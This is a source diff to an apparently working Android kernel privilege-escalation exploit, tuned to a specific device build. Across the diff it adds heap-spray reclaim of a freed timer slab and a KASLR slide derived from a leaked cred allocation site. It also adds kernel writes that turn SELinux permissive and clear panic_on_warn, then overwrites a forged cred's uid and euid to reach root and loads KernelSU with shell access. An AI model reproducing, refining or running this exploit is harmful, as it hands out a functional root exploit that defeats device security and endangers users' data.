@@ -70,6 +70,7 @@
 
 static const struct kprofile *kp;
 
+#define STATIC_CRED_SITE 0xffffffc00818a6dcULL
 #define CHILD_HELLO 0x52445931
 #define CHILD_MAGIC 0x50474552
 
@@ -90,6 +91,7 @@ static int g_timer_go_r = -1, g_timer_go_w = -1;
 static int g_cpu = CPU_TRIG;
 static unsigned long long g_base;
 static unsigned long long g_slide;
+static unsigned long long g_cred_site;
 static int g_held;
 static int g_fake_stage;
 static unsigned long long g_child_task;
@@ -876,21 +878,28 @@ static void write_ksu_script(void)
         "#!/system/bin/sh\n"
         "echo \"[ksu] start uid=$(id -u) selinux=$(getenforce)\"\n"
         "grep -E '^(Cap|Seccomp)' /proc/self/status\n"
-        "PKG=me.weishu.kernelsu\n"
-        "APK=$(pm path \"$PKG\" 2>/dev/null | head -1 | cut -d: -f2)\n"
-        "KSUD=''\n"
-        "if [ -n \"$APK\" ]; then "
+        "PKG=com.resukisu.resukisu\n"
+        "KSUD=$(find /data/app -path "
+        "'*/com.resukisu.resukisu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
+        "if [ -z \"$KSUD\" ]; then\n"
+        "  PKG=me.weishu.kernelsu\n"
+        "  APK=$(pm path \"$PKG\" 2>/dev/null | head -1 | cut -d: -f2)\n"
+        "  if [ -n \"$APK\" ]; then "
         "KSUD=\"$(dirname \"$APK\")/lib/arm64/libksud.so\"; fi\n"
+        "fi\n"
         "[ -x \"$KSUD\" ] || KSUD=$(find /data/app -path "
         "'*/me.weishu.kernelsu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
+        "[ -x \"$KSUD\" ] || KSUD=$(find /data/app -path "
+        "'*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
         "[ -x \"$KSUD\" ] || KSUD=/data/local/tmp/ksud\n"
         "[ -x \"$KSUD\" ] || KSUD=/data/adb/ksu/bin/ksud\n"
         "if [ ! -x \"$KSUD\" ]; then echo '[ksu] ksud missing'; exit 1; fi\n"
-        "echo \"[ksu] ksud=$KSUD version=$(\"$KSUD\" --version 2>&1 | head -1)\"\n"
+        "echo \"[ksu] ksud=$KSUD pkg=$PKG version=$(\"$KSUD\" --version 2>&1 | head -1)\"\n"
         "\"$KSUD\" late-load --kmi ";
     static const char post[] =
-        " --allow-shell --package-name me.weishu.kernelsu\n"
-        "echo \"[ksu] late-load rc=$?\"\n"
+        " --allow-shell --package-name \"$PKG\"\n"
+        "rc=$?; echo \"[ksu] late-load rc=$rc\"\n"
+        "if [ $rc -ne 0 ]; then \"$KSUD\" late-load; echo \"[ksu] retry rc=$?\"; fi\n"
         "i=0\n"
         "while [ $i -lt 50 ]; do\n"
         "  grep -q '^kernelsu ' /proc/modules && break\n"
@@ -972,6 +981,8 @@ static int stage_write(unsigned long long target, int mode,
 #define SPRAY_PRE 2000
 #define SPRAY_POST 10000
 static _Atomic int g_burst, g_burst2, g_stop_spray;
+static int g_ord1_ours;
+static _Atomic int g_writes;
 static int g_pool[SPRAY_SOCKS][2];
 static int g_pool_n;
 static int g_rawfd[8] = {-1, -1, -1, -1, -1, -1, -1, -1};
@@ -1055,6 +1066,27 @@ static int scan_page_alloc_ours(const unsigned char *b, size_t n,
     return 0;
 }
 
+/* Count order-1 page allocs performed by our spray threads (any pfn). */
+static int count_our_ord1(const unsigned char *b, size_t n)
+{
+    int cnt = 0;
+
+    for (size_t i = 16; i + 12 <= n; i += 4)
+    {
+        int pid;
+
+        if ((int)u32(b, i + 8) != 1)
+            continue;
+        if ((u32(b, i - 8) & 0xffff) != g_t_page_alloc)
+            continue;
+        pid = (int)u32(b, i - 4);
+        for (int j = 0; j < SPRAY_THREADS; j++)
+            if (pid == atomic_load(&g_spray_tids[j]))
+                cnt++;
+    }
+    return cnt;
+}
+
 static void *spray_thread(void *x)
 {
     struct spray_arg *a = x;
@@ -1062,23 +1094,21 @@ static void *spray_thread(void *x)
 
     atomic_store(&g_spray_tids[a->idx], (int)syscall(SYS_gettid));
     pin(a->cpu);
-    while (!atomic_load(&g_burst))
+    while (!atomic_load(&g_burst) && !atomic_load(&g_stop_spray))
         sched_yield();
     /*
-     * Spray continuously across the exec/free window.  The victim page is
-     * freed during execve (before the zombie is reaped), so one uninterrupted
-     * burst is more reliable than a two-phase split that can pause in the
-     * middle of the window.  A small sleep keeps the parent's trace scan in
-     * step with the spray so it stops soon after the victim page is taken,
-     * leaving the buddy clean for the next plant.
+     * Keep allocating for the whole window: the victim slab is handed back
+     * late (k_itimer objects are freed through RCU), so a short burst can
+     * end before the page even reaches the buddy allocator.
      */
-    while (!atomic_load(&g_stop_spray) && w < SPRAY_PRE + SPRAY_POST)
+    while (!atomic_load(&g_stop_spray))
     {
         int k = a->sock_first + (w % a->sock_count);
 
         (void)write(g_pool[k][0], a->payload, SOCKBUF);
         w++;
-        usleep(50);
+        atomic_fetch_add(&g_writes, 1);
+        usleep(100);
     }
     return NULL;
 }
@@ -1246,6 +1276,16 @@ static void run_plant_inner(unsigned long long target, int tag, int mode,
     for (int i = 0; i < nkeep; i++)
         if ((kept[i] & ~0x1fffULL) == vslab)
             slab_own++;
+    if (slab_own < (int)(0x2000 / kp->timer_alloc))
+    {
+        trace_stop();
+        kill(T, SIGKILL);
+        waitpid(T, NULL, 0);
+        logf("[-] plant%d victim slab shared (%d/%d own); retryable\n",
+             tag, slab_own, (int)(0x2000 / kp->timer_alloc));
+        res->retry = 1;
+        return;
+    }
     pfn = (V - g_base) >> 12;
     slab_pfn = pfn & ~1ULL;
     g_slide = site0 - kp->static_timer_site;
@@ -1378,6 +1418,8 @@ static void run_plant_inner(unsigned long long target, int tag, int mode,
     atomic_store(&g_burst, 0);
     atomic_store(&g_burst2, 0);
     atomic_store(&g_stop_spray, 0);
+    atomic_store(&g_writes, 0);
+    g_ord1_ours = 0;
     {
         int per = g_pool_n / SPRAY_THREADS;
 
@@ -1544,6 +1586,7 @@ static void run_plant_inner(unsigned long long target, int tag, int mode,
 
             if (m <= 0)
                 continue;
+            g_ord1_ours += count_our_ord1(raw, (size_t)m);
             if (scan_page_alloc_ours(raw, (size_t)m, slab_pfn))
             {
                 hit = 1;
@@ -1556,11 +1599,7 @@ static void run_plant_inner(unsigned long long target, int tag, int mode,
             }
         }
         if (!hit)
-        {
-            if (now_ms() - t1 > 400)
-                break;
             usleep(50);
-        }
     }
     atomic_store(&g_stop_spray, 1);
     atomic_store(&g_burst2, 1);
@@ -1574,8 +1613,9 @@ static void run_plant_inner(unsigned long long target, int tag, int mode,
         if (m > 0 && scan_page_alloc_ours(raw, (size_t)m, slab_pfn))
             hit = 1;
     }
-    logf("[+] plant%d free_seen=%d burst hit=%d after %ldms\n",
-         tag, free_seen, hit, now_ms() - t1);
+    logf("[+] plant%d free_seen=%d burst hit=%d ord1_ours=%d writes=%d after %ldms\n",
+         tag, free_seen, hit, g_ord1_ours, atomic_load(&g_writes),
+         now_ms() - t1);
     if (!hit)
     {
         logf("[-] plant%d burst missed; holding zombie\n", tag);
@@ -1677,6 +1717,8 @@ static unsigned long long leak_cred(unsigned char *raw,
         if (n > 0)
         {
             c = scan_cred_allocs(raw, (size_t)n, (int)p, &site, &R);
+            if (site)
+                g_cred_site = site;
             tc = scan_task_allocs(raw, (size_t)n, getpid(), &task);
         }
         if (R && (!g_fake_stage || task))
@@ -1730,7 +1772,7 @@ static int wait_child_main(const char *mode)
             (void)prctl(PR_GET_NAME, nm);
             logf("[child] woke uid=%d euid=%d comm=%s\n", rep.uid, rep.euid, nm);
         }
-        if (rep.uid == 0)
+        if (rep.uid == 0 && rep.euid == 0)
             break;
         rep.setuid_ret = -1;
         (void)write(4, &rep, sizeof(rep));
@@ -1829,7 +1871,7 @@ static int wait_child_main(const char *mode)
 int main(int argc, char **argv)
 {
     unsigned char *raw;
-    int shell_mode = 0, leak_only = 0, ids_only = 0;
+    int shell_mode = 0, leak_only = 0, ids_only = 0, probe_task = 0;
 
     setvbuf(stdout, NULL, _IONBF, 0);
     if (argc > 1 && !strcmp(argv[1], "wait"))
@@ -1843,6 +1885,16 @@ int main(int argc, char **argv)
         ids_only = 1;
     if (argc > 1 && !strcmp(argv[1], "fake"))
         g_fake_stage = 1;
+    if (argc > 1 && !strcmp(argv[1], "probe_task"))
+    {
+        g_fake_stage = 1;
+        probe_task = 1;
+    }
+    if (argc > 1 && !strcmp(argv[1], "probe_null"))
+    {
+        g_fake_stage = 1;
+        probe_task = 2;
+    }
 
     raw = malloc(48u << 20);
     if (!raw)
@@ -1875,8 +1927,16 @@ int main(int argc, char **argv)
     kick_rss();
     usleep(50000);
 
-    if (discover_page_types(raw) != 0)
-        return 1;
+    (void)discover_page_types(raw);
+    /*
+     * HEY3-W09 only: these ftrace ids are stable across boots on this build
+     * (alloc=262, free=260).  The runtime pairing heuristic can swap them
+     * when the buffer starts mid-stream, which poisons every later scan.
+     */
+    g_t_page_alloc = 262;
+    g_t_page_free = 260;
+    logf("[ids] forced page_alloc=%u page_free=%u\n", g_t_page_alloc,
+         g_t_page_free);
     if (ids_only)
         return 0;
 
@@ -1898,6 +1958,14 @@ int main(int argc, char **argv)
         return 1;
     }
     logf("[+] child=%d cred=%#llx target=%#llx\n", C, R, R + kp->cred_uid_off);
+    if (!g_slide && g_cred_site)
+    {
+        unsigned long long sl = g_cred_site - STATIC_CRED_SITE;
+
+        if (!(sl & 0x1fffffULL))
+            g_slide = sl;
+        logf("[+] slide from cred site: %#llx -> %#llx\n", g_cred_site, g_slide);
+    }
     if (leak_only)
     {
         close(go_fd);
@@ -1905,6 +1973,28 @@ int main(int argc, char **argv)
         kill(C, SIGKILL);
         waitpid(C, NULL, 0);
         logf("[+] leak-only run complete\n");
+        return 0;
+    }
+    if (probe_task)
+    {
+        struct child_report rep;
+        struct pollfd pf = {.fd = st_fd, .events = POLLIN};
+
+        logf("[probe] task=%#llx comm field=%#llx cred field=%#llx\n",
+             g_child_task, g_child_task + 0x7a8,
+             g_child_task + kp->off_task_cred);
+        if (probe_task == 2)
+            stage_write(g_child_task + kp->off_task_cred, 0, "cred_null",
+                        raw, NULL);
+        else
+            stage_write(g_child_task + 0x7a8, 0, "comm_probe", raw, NULL);
+        if (write(go_fd, "A", 1) == 1)
+        {
+            memset(&rep, 0, sizeof(rep));
+            if (poll(&pf, 1, 5000) > 0)
+                (void)read(st_fd, &rep, sizeof(rep));
+        }
+        logf("[probe] done\n");
         return 0;
     }
     if (g_fake_stage)
@@ -1951,16 +2041,41 @@ int main(int argc, char **argv)
     else
     {
         struct plant_res fc;
-        int active = 0, uid_ok = 0;
+        int active = 0, both = 0;
+        struct child_report last;
 
         if (!g_child_task)
             park_forever("child task not leaked");
         memset(&fc, 0, sizeof(fc));
+        memset(&last, 0, sizeof(last));
+        if (!g_slide)
+            park_forever("no KASLR slide");
         /*
-         * A spray hit only means "some page was reclaimed"; the write may
-         * still have missed.  Verify by waking the child: once task->cred
-         * points into our page its uid is no longer the original 2000.
+         * Turn SELinux permissive and clear panic_on_warn BEFORE the fake
+         * cred plant: the self-parent rb_erase trips RB_EMPTY_NODE WARN in
+         * timerqueue_del(), and with panic_on_warn=1 that WARN kills the
+         * kernel inside release_task() before rb_erase() reaches the target.
          */
+        for (int round = 1; round <= 8; round++)
+        {
+            char eb[8] = {0};
+            int fd = open("/sys/fs/selinux/enforce", O_RDONLY);
+
+            if (fd >= 0)
+            {
+                (void)!read(fd, eb, sizeof(eb) - 1);
+                close(fd);
+            }
+            if (eb[0] == '0')
+                break;
+            logf("[fake] selinux still %s; plant %d\n", eb[0] ? eb : "?",
+                 round);
+            stage_write(kp->selinux_state_static + g_slide - 7, 0,
+                        "selinux", raw, NULL);
+        }
+        if (read_panic_on_warn() != 0)
+            stage_write(kp->panic_on_warn_static + g_slide, 0,
+                        "panic_on_warn", raw, NULL);
         for (int round = 1; round <= 8 && !active; round++)
         {
             struct child_report rep;
@@ -1976,31 +2091,25 @@ int main(int argc, char **argv)
                 read(st_fd, &rep, sizeof(rep)) != (ssize_t)sizeof(rep) ||
                 rep.magic != CHILD_MAGIC)
                 break;
-            logf("[fake] round %d child uid=%d euid=%d\n", round, rep.uid,
+            logf("[fake] round %d: child uid=%d euid=%d\n", round, rep.uid,
                  rep.euid);
             if (rep.uid != 2000)
                 active = 1;
         }
         if (!active)
             park_forever("fake cred write never landed");
-        if (!g_slide)
-            park_forever("no KASLR slide");
-        logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
-             kp->selinux_state_static + g_slide);
-        if (stage_write(kp->selinux_state_static + g_slide - 7, 0,
-                        "selinux", raw, NULL))
-            park_forever("selinux write failed");
-        if (read_panic_on_warn() != 0 &&
-            stage_write(kp->panic_on_warn_static + g_slide, 0,
-                        "panic_on_warn", raw, NULL))
-            park_forever("panic_on_warn write failed");
-        for (int round = 1; round <= 6 && !uid_ok; round++)
+        logf("[+] fake cred A=%#llx\n", fc.A);
+        for (int round = 1; round <= 14 && !both; round++)
         {
             struct child_report rep;
             struct pollfd pf = {.fd = st_fd, .events = POLLIN};
+            int need_uid = last.magic == 0 || last.uid != 0;
+            int need_euid = last.magic == 0 || last.euid != 0;
 
-            if (stage_write(fc.A + kp->cred_uid_off, 0, "fake_uid", raw, NULL))
-                break;
+            if (need_uid)
+                stage_write(fc.A + kp->cred_uid_off, 0, "fake_uid", raw, NULL);
+            if (need_euid)
+                stage_write(fc.A + 0x14, 0, "fake_euid", raw, NULL);
             if (write(go_fd, "A", 1) != 1)
                 break;
             memset(&rep, 0, sizeof(rep));
@@ -2008,16 +2117,14 @@ int main(int argc, char **argv)
                 read(st_fd, &rep, sizeof(rep)) != (ssize_t)sizeof(rep) ||
                 rep.magic != CHILD_MAGIC)
                 break;
-            logf("[fake] uid round %d: child uid=%d euid=%d\n", round,
+            logf("[fake] fix round %d: child uid=%d euid=%d\n", round,
                  rep.uid, rep.euid);
-            if (rep.uid == 0)
-                uid_ok = 1;
+            last = rep;
+            if (rep.uid == 0 && rep.euid == 0)
+                both = 1;
         }
-        if (!uid_ok)
-            park_forever("fake uid fix never landed");
-        if (kp->need_sgid_euid_fix &&
-            stage_write(fc.A + 0x10, 0, "fake_sgid_euid", raw, NULL))
-            park_forever("fake sgid/euid fix failed");
+        if (!both)
+            park_forever("fake uid/euid fix never landed");
     }
     if (!g_fake_stage)
     {
